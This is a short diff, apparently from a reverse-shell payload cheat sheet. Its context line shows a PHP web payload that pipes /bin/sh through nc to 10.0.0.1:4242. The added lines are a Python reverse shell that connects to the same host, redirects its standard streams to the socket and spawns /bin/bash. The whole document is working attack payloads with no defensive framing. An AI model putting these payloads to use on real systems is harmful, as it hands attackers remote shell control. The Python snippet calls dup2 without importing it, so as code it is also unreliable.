@@ -4,3 +4,14 @@
 ```
 <?php system('rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.0.0.1 4242 >/tmp/f');?>
 ```
+
+```
+import socket
+import pty
+s = socket.socket(socket.AF_INET,socket.SOCK_STREAM)
+s.connect(("10.0.0.1",4242))
+dup2(s.fileno(),0)
+dup2(s.fileno(),1)
+dup2(s.fileno(),2)
+pty.spawn("/bin/bash")
+```
